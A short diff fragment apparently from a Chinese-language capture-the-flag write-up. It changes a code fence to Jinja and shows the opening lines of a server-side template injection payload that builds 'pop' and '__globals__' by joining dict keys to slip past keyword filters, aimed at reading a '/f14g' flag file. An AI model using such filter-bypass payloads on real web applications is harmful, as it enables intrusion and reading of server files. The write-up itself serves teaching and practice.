@@ -150,7 +150,7 @@ Cookie: token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJyb25vdmEiLCJ1aWQiO
 
 发现有个 `/f14g`，读出来
 
-```
+```jinja
 {% set pop=dict(po=a,p=b)|join %}
 
 {% set globals=dict(__globals=a,__=b)|join %}
